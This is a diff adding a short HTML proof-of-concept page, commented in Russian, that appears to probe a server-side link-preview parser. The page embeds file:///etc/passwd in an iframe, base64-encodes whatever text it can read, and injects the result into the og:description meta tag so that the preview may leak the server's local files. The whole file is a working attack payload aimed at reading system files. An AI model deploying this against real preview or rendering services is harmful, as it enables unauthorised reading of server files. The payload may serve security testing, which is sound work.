@@ -1,0 +1,32 @@
+<!doctype html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>iframe file PoC</title>
+
+<!-- серверный превью-парсер прочитает эти meta из сырого HTML -->
+<meta property="og:title" content="iframe-file-test">
+<meta property="og:description" content="ORIGINAL-D">
+<meta property="og:image" content="https://httpbingo.org/image/png">
+</head>
+<body>
+
+<iframe id="f" src="file:///etc/passwd" style="width:400px;height:200px"></iframe>
+
+<script>
+(function () {
+  var out = 'NO-DATA';
+  try {
+    var doc = document.getElementById('f').contentDocument;
+    var text = doc && doc.body ? doc.body.innerText : 'NO-DOC';
+    out = btoa(text);                       // base64 содержимого iframe
+  } catch (e) {
+    out = 'ERR:' + e.name + ':' + e.message;
+  }
+  var m = document.querySelector('meta[property="og:description"]');
+  if (m) m.setAttribute('content', out);   // попытка подменить og:description
+})();
+</script>
+
+</body>
+</html>
